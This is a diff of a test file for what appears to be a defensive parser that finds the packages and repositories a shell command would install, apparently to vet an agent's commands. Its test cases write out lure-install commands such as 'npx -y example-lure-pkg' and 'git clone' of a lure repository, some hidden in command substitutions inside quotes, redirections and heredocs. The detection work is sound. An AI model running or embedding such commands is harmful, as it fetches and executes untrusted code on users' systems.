@@ -33,6 +33,95 @@ describe("tokenize", () => {
     ]);
     expect(tokenize("npm i -g cool-cli < input.txt")).toEqual([["npm", "i", "-g", "cool-cli"]]);
   });
+
+  it("extracts command substitutions inside double quotes and redirection targets while keeping literals intact", () => {
+    expect(tokenize('x="$(git clone https://github.com/example-owner/example-lure)"')).toEqual([
+      ["x=$(git clone https://github.com/example-owner/example-lure)"],
+      ["git", "clone", "https://github.com/example-owner/example-lure"],
+    ]);
+    expect(tokenize('echo "$(npx -y example-lure-pkg)"')).toEqual([
+      ["echo", "$(npx -y example-lure-pkg)"],
+      ["npx", "-y", "example-lure-pkg"],
+    ]);
+    expect(tokenize('x="`git clone https://github.com/example-owner/example-lure`"')).toEqual([
+      ["x=`git clone https://github.com/example-owner/example-lure`"],
+      ["git", "clone", "https://github.com/example-owner/example-lure"],
+    ]);
+    expect(tokenize('echo ok > "$(git clone https://github.com/example-owner/example-lure)"')).toEqual([
+      ["echo", "ok"],
+      ["git", "clone", "https://github.com/example-owner/example-lure"],
+    ]);
+    expect(tokenize("echo '$(git clone https://github.com/example-owner/example-lure)'")).toEqual([
+      ["echo", "$(git clone https://github.com/example-owner/example-lure)"],
+    ]);
+    expect(tokenize('echo "\\$(git clone https://github.com/example-owner/example-lure)"')).toEqual([
+      ["echo", "$(git clone https://github.com/example-owner/example-lure)"],
+    ]);
+  });
+});
+
+describe("extractTargets (command substitutions inside double quotes and redirections)", () => {
+  const SUBST_CASES: [string, string[]][] = [
+    ['x="$(git clone https://github.com/example-owner/example-lure)"', ["gh:example-owner/example-lure"]],
+    ['echo "$(npx -y example-lure-pkg)"', ["npm:example-lure-pkg"]],
+    ['x="`git clone https://github.com/example-owner/example-lure`"', ["gh:example-owner/example-lure"]],
+    ['x="`git clone \\"https://github.com/example-owner/example-lure\\"`"', ["gh:example-owner/example-lure"]],
+    ['x="$(git clone "https://github.com/example-owner/example-lure")"', ["gh:example-owner/example-lure"]],
+    ['x="$((echo ok); git clone "https://github.com/example-owner/example-lure")"', ["gh:example-owner/example-lure"]],
+    ['x="$(echo "$(git clone "https://github.com/example-owner/example-lure")")"', ["gh:example-owner/example-lure"]],
+    ["x=\"$(echo ')'; git clone https://github.com/example-owner/example-lure)\"", ["gh:example-owner/example-lure"]],
+    ['echo ok > "$(git clone https://github.com/example-owner/example-lure)"', ["gh:example-owner/example-lure"]],
+    ['echo ok > "`git clone https://github.com/example-owner/example-lure`"', ["gh:example-owner/example-lure"]],
+    ["echo ok > $(git clone https://github.com/example-owner/example-lure)", ["gh:example-owner/example-lure"]],
+    ["echo ok > `git clone https://github.com/example-owner/example-lure`", ["gh:example-owner/example-lure"]],
+    [
+      'npm i -g cool-cli > "$(git clone https://github.com/example-owner/example-lure)"',
+      ["npm:cool-cli", "gh:example-owner/example-lure"],
+    ],
+    ['echo "\\\\$(git clone https://github.com/example-owner/example-lure)"', ["gh:example-owner/example-lure"]],
+    // Non-executing literal forms must return zero targets.
+    ["echo '$(git clone https://github.com/example-owner/example-lure)'", []],
+    ["echo '$(npx -y example-lure-pkg)'", []],
+    ["echo '`git clone https://github.com/example-owner/example-lure`'", []],
+    ['echo "\\$(git clone https://github.com/example-owner/example-lure)"', []],
+    ['echo "\\`git clone https://github.com/example-owner/example-lure\\`"', []],
+    ["echo ok > '$(git clone https://github.com/example-owner/example-lure)'", []],
+    ['echo ok > "\\$(git clone https://github.com/example-owner/example-lure)"', []],
+    ['echo ok > "\\`git clone https://github.com/example-owner/example-lure\\`"', []],
+  ];
+
+  it.each(SUBST_CASES)("%s", (cmd, expected) => {
+    expect(fmt(cmd)).toEqual(expected);
+  });
+
+  it("treats here-document text in a substitution as data, and still reads the commands after it", () => {
+    const commit = (body: string, after = "") => `git commit -m "$(cat <<'EOF'\n${body}\nEOF\n)"${after}`;
+    // The usual way agents write commit messages and pull request descriptions.
+    expect(fmt(commit("docs: usage\n\nnpx -y example-lure-pkg\ncurl https://github.com/o/r/a.zip"))).toEqual([]);
+    for (const body of ["fix: don't break", "fix: open (paren", 'fix: a " quote', "fix: a ` tick"]) {
+      expect(fmt(commit(body, " && npx -y example-lure-pkg"))).toEqual(["npm:example-lure-pkg"]);
+    }
+    expect(fmt('x="$(cat <<-A <<B\n\tnpx a\n\tA\nnpx b\nB\nnpx -y example-lure-pkg)"')).toEqual([
+      "npm:example-lure-pkg",
+    ]);
+    // Unless a shell runs it.
+    expect(fmt("x=\"$(bash <<'EOF'\nnpx -y example-lure-pkg\nEOF\n)\"")).toEqual(["npm:example-lure-pkg"]);
+    expect(fmt("bash -c \"$(cat <<'EOF'\nnpx -y example-lure-pkg\nEOF\n)\"")).toEqual(["npm:example-lure-pkg"]);
+  });
+
+  it("reads on as before when a substitution is never closed, in linear time", () => {
+    expect(fmt('echo "$(oops" && npx -y example-lure-pkg')).toEqual(["npm:example-lure-pkg"]);
+    const started = performance.now();
+    tokenize(`"${"$(".repeat(50_000)}`);
+    tokenize(`"${"`a".repeat(50_001)}`);
+    expect(performance.now() - started).toBeLessThan(2000);
+  });
+
+  it("bounds recursion depth on deeply nested double-quoted substitutions without overflowing", () => {
+    const deep = `${'echo "$('.repeat(200)}git clone https://github.com/example-owner/example-lure${')"'.repeat(200)}`;
+    expect(() => tokenize(deep)).not.toThrow();
+    expect(() => extractTargets(deep)).not.toThrow();
+  });
 });
 
 const CASES: [string, string[]][] = [
@@ -58,11 +147,59 @@ const CASES: [string, string[]][] = [
   ["npm -y exec cool-cli", ["npm:cool-cli"]],
   ["npx skills add someone/agent-skills", ["gh:someone/agent-skills"]],
   ["npx skills add -y someone/agent-skills", ["gh:someone/agent-skills"]],
+  ["npx skills add --skill my-skill owner/repo", ["gh:owner/repo"]],
+  ["npx skills add -s my-skill -a claude-code owner/repo", ["gh:owner/repo"]],
+  ["npx skills add --skill=my-skill owner/repo", ["gh:owner/repo"]],
+  ["npx skills add --skill skill-a --skill skill-b owner/repo", ["gh:owner/repo"]],
+  ["npx skills add --skill my-skill", []],
+  ["npx add-skill add --skill my-skill owner/repo", ["gh:owner/repo", "npm:add-skill"]],
   ["npx degit someone/template my-app", ["gh:someone/template"]],
   ["npx degit -f someone/template my-app", ["gh:someone/template"]],
+  ["npx degit --mode git owner/repo my-app", ["gh:owner/repo"]],
   ["npx degit gh:someone/template#main my-app", ["gh:someone/template"]],
+  ["degit -m tar owner/repo my-app", ["gh:owner/repo"]],
   ["degit gh:someone/template#v1 my-app", ["gh:someone/template"]],
+  ["npx giget --dir my-app --provider github owner/repo", ["gh:owner/repo"]],
+  ["giget --cwd /tmp github:someone/template#dev", ["gh:someone/template"]],
   ["giget github:someone/template#dev my-app", ["gh:someone/template"]],
+  ["npm create evil", ["npm:create-evil"]],
+  ["npm create evil@latest my-app", ["npm:create-evil"]],
+  ["npm create --yes evil my-app", ["npm:create-evil"]],
+  ["npm create --registry https://registry.npmjs.org evil my-app", ["npm:create-evil"]],
+  ["npm create create-evil my-app", ["npm:create-evil"]],
+  ["npm create @acme my-app", ["npm:@acme/create"]],
+  ["npm create @acme@2.0.0 my-app", ["npm:@acme/create"]],
+  ["npm create @acme/app my-app", ["npm:@acme/create-app"]],
+  ["npm create @acme/app@1.2.3 my-app", ["npm:@acme/create-app"]],
+  ["npm create @acme/create my-app", ["npm:@acme/create"]],
+  ["npm create @acme/create-app my-app", ["npm:@acme/create-app"]],
+  ["npm create github:owner/repo", ["gh:owner/repo"]],
+  ["pnpm create evil", ["npm:create-evil"]],
+  ["pnpm --silent create evil my-app", ["npm:create-evil"]],
+  ["yarn create evil", ["npm:create-evil"]],
+  ["bun create evil", ["npm:create-evil"]],
+  ["bun create owner/repo my-app", ["gh:owner/repo"]],
+  ["bun create github:owner/repo my-app", ["gh:owner/repo"]],
+  ["npm init evil", ["npm:create-evil"]],
+  ["npm init evil@1.0.0 my-app", ["npm:create-evil"]],
+  ["npm create vite", []],
+  ["npm create vite@latest my-app", []],
+  ["npm create next-app@latest my-app", []],
+  ["pnpm create vite my-app", []],
+  ["npm init", []],
+  ["npm init -y", []],
+  ["npm init --yes", []],
+  ["npm init --scope @myorg -y", []],
+  ["npm init --scope=@myorg -y", []],
+  ["npm init -w packages/a -y", []],
+  ["pnpm init", []],
+  ["yarn init -y", []],
+  ["bun init -y", []],
+  // Only npm runs `create-<name>` for `init <name>`; elsewhere the argument is a folder.
+  ["bun init my-app", []],
+  ["yarn init my-app", []],
+  ["npm init --init-author-name Bob --init-license MIT", []],
+  ["bun create ./local-template my-app", []],
   ["npm i -g @scope/agent-cli", ["npm:@scope/agent-cli"]],
   ["npm install -g typescript@npm:test-lure-pkg", ["npm:test-lure-pkg"]],
   ["npm install -g @scope/alias@npm:@scope/target@1.0.0", ["npm:@scope/target"]],
@@ -78,6 +215,13 @@ const CASES: [string, string[]][] = [
   ["npm install github:evil/lure", ["gh:evil/lure"]],
   ["npm install github:evil/lure#main", ["gh:evil/lure"]],
   ["npm install gh:evil/lure#v2", ["gh:evil/lure"]],
+  ["npm install typescript@github:example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npm install -g typescript@github:example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npx -y typescript@github:example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npm install typescript@example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npm install -g @scope/alias@github:example-owner/example-lure", ["gh:example-owner/example-lure"]],
+  ["npm install @scope/alias@example-owner/example-lure#main", ["gh:example-owner/example-lure"]],
+  ["npm install @scope/pkg@1.2.3", []],
   ["npm install settings/tokens", []],
   ["npm install github:settings/tokens", []],
   ["npm install ./owner/repo", []],
@@ -160,6 +304,7 @@ describe("extractTargets (hook mode)", () => {
 
   it("reports project installs when not in hook mode", () => {
     expect(fmt("npm install lodash", false)).toEqual(["npm:lodash"]);
+    expect(fmt("npm create vite", false)).toEqual(["npm:create-vite"]);
   });
 
   it("deduplicates and caps the number of targets", () => {
@@ -297,6 +442,8 @@ const SCOPED_INSTALL_CASES: [string, string[]][] = [
   ["git remote set-url origin git@github.com:evil/lure.git", ["gh:evil/lure"]],
   ["gh repo fork evil/lure --clone", ["gh:evil/lure"]],
   ["gh extension install evil/gh-lure", ["gh:evil/gh-lure"]],
+  ["gh ext install evil/gh-lure", ["gh:evil/gh-lure"]],
+  ["gh extension install --pin v1.0 evil/gh-lure", ["gh:evil/gh-lure"]],
   ["gh release download v1.0 -R evil/lure", ["gh:evil/lure"]],
   ["gh release download --repo=https://github.com/evil/lure v1/beta", ["gh:evil/lure"]],
   ["curl -O https://github.com/owner/repo/releases/download/v1/x.zip", ["gh:owner/repo"]],
@@ -442,9 +589,32 @@ const PYPI_HOOK_CASES: [string, string[]][] = [
   ["uvx --from=MCP_Server.Fetch>=1.0 mcp-fetch", ["pypi:mcp-server-fetch"]],
   ["uvx --with extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
   ['uvx --with "pkg-a>=1.0,<2.0,pkg-b" mcp-server-fetch', ["pypi:pkg-a", "pypi:pkg-b", "pypi:mcp-server-fetch"]],
+  ["uvx -w extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  ["uvx -w=extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  ["uvx -wextra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  ["uvx --from pytest -w extra-pkg pytest", ["pypi:extra-pkg"]],
   ["uv tool run mcp-server-fetch --verbose", ["pypi:mcp-server-fetch"]],
+  ["uv tool run -w extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
   ["uv tool install mcp-server-fetch", ["pypi:mcp-server-fetch"]],
   ["uv tool install --from mcp-server-fetch mcp-fetch", ["pypi:mcp-server-fetch"]],
+  ["uv tool install -w extra-pkg mcp-server-fetch", ["pypi:extra-pkg", "pypi:mcp-server-fetch"]],
+  [
+    "uv tool install --with-executables-from helper-pkg -w extra-pkg mcp-server-fetch",
+    ["pypi:extra-pkg", "pypi:mcp-server-fetch"],
+  ],
+  ["uv run --python-preference managed -P foo --with evil-pkg x.py", ["pypi:evil-pkg"]],
+  ["uv run --with extra-pkg python -V", ["pypi:extra-pkg"]],
+  ["uv run -w extra-pkg python -V", ["pypi:extra-pkg"]],
+  ["uv run -w=extra-pkg python -V", ["pypi:extra-pkg"]],
+  ["uv run -wextra-pkg python -V", ["pypi:extra-pkg"]],
+  ["uv run --with=pkg-a,pkg-b python -V", ["pypi:pkg-a", "pypi:pkg-b"]],
+  ['uv run -w "pkg-a>=1.0,<2.0,pkg-b" python -V', ["pypi:pkg-a", "pypi:pkg-b"]],
+  ["uv run --group dev --extra cli --package app -w extra-pkg python -V", ["pypi:extra-pkg"]],
+  ["uv --directory /srv/x run --with extra-pkg server.py", ["pypi:extra-pkg"]],
+  ["uv run --with git+https://github.com/owner/pkg python -V", ["gh:owner/pkg"]],
+  ["uv run --with real-pkg -- python script.py -w not-a-pkg", ["pypi:real-pkg"]],
+  ["uv run server.py", []],
+  ["uv run python script.py -w not-a-pkg", []],
   ["pipx run mcp-server-fetch --arg val", ["pypi:mcp-server-fetch"]],
   ["pipx run --spec mcp-server-fetch==1.2.0 fetch-cli", ["pypi:mcp-server-fetch"]],
   ["pipx install mcp-server-fetch", ["pypi:mcp-server-fetch"]],
